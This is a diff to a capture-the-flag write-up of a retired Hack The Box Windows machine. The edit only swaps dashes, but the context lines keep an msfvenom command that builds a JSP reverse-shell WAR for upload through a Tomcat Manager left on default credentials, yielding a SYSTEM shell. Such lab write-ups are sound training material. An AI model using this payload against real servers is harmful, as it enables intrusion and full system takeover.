@@ -8,7 +8,7 @@ tags: [htb, windows, tomcat, default-creds, war]
 summary: Apache Tomcat Manager with default credentials allows a malicious WAR upload, giving a shell as NT AUTHORITY\SYSTEM.
 ---
 
-> Retired machine. Credentials and flags redacted — solve it yourself.
+> Retired machine. Credentials and flags redacted - solve it yourself.
 
 ## Summary
 Apache Tomcat Manager with default credentials → deploy a malicious WAR → shell as `NT AUTHORITY\SYSTEM`.
@@ -29,7 +29,7 @@ nmap -sC -sV -p- 10.129.136.9 -v
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=<your-ip> LPORT=<your-port> -f war > shell.war
 ```
 - Set up a listener, upload `shell.war` via the Manager, trigger it.
-- Shell returned as `NT AUTHORITY\SYSTEM` — already highest privilege.
+- Shell returned as `NT AUTHORITY\SYSTEM` - already highest privilege.
 
 ## Post-Exploitation
 Both flags were in the `flags` folder on the Administrator and Guest desktops.
